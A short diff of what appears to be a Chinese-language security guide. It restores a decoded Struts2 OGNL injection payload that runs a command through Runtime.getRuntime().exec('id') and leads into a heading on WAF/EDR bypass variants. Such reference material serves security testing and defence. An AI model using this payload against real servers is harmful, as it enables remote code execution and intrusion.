@@ -418,7 +418,7 @@ Content-Type: application/x-www-form-urlencoded
 id=%25%7b%23dm%3d%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS.%40java.lang.Runtime%40getRuntime().exec(%27id%27)%7d
 
 # 解码后
-id=%{#dm=@ognl.OgnlContext@<EMAIL-REDACTED>@getRuntime().exec('id')}
+id=%{#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS.@java.lang.Runtime@getRuntime().exec('id')}
 ```
 
 **WAF/EDR 绕过变体：**
